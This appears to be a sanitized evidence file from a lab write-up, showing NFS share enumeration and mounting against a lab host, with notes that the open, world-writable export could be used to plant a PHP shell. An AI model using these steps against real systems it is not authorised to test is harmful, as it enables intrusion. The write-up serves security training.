@@ -1,0 +1,28 @@
+Wordplay (HackSmarter Labs) — Redacted Evidence: NFS Export and Mount
+=====================================================================
+
+Host: 10.0.18.156
+Source: lab console transcript, sanitized for public release.
+
+$ showmount -e 10.0.18.156
+Export list for 10.0.18.156:
+/var/nfs/documents *
+
+$ sudo mkdir -p /tmp/wordplay-nfs
+$ sudo mount -t nfs 10.0.18.156:/var/nfs/documents /tmp/wordplay-nfs
+$ mount | grep wordplay
+10.0.18.156:/var/nfs/documents on /tmp/wordplay-nfs type nfs4
+(rw,relatime,vers=4.2,rsize=262144,wsize=262144,hard,proto=tcp,sec=sys,addr=10.0.18.156)
+
+$ ls -la /tmp/wordplay-nfs
+total 572
+drwxrwxrwx  2 nobody nogroup   4096 May 19  2026 .
+drwxrwxrwt 16 root   root       780 Dec 22 19:04 ..
+-rw-rw-r--  1 shrdx  shrdx   296436 May 19  2026 Employee Handbook.pdf
+-rw-rw-r--  1 shrdx  shrdx   278085 May 19  2026 Internal News.pdf
+
+Notes
+-----
+- Export wildcard `*` allows any client to mount.
+- Share mode `drwxrwxrwx` is world-writable: write primitive for PHP shell.
+- Client-side tunnel address is redacted from published output.
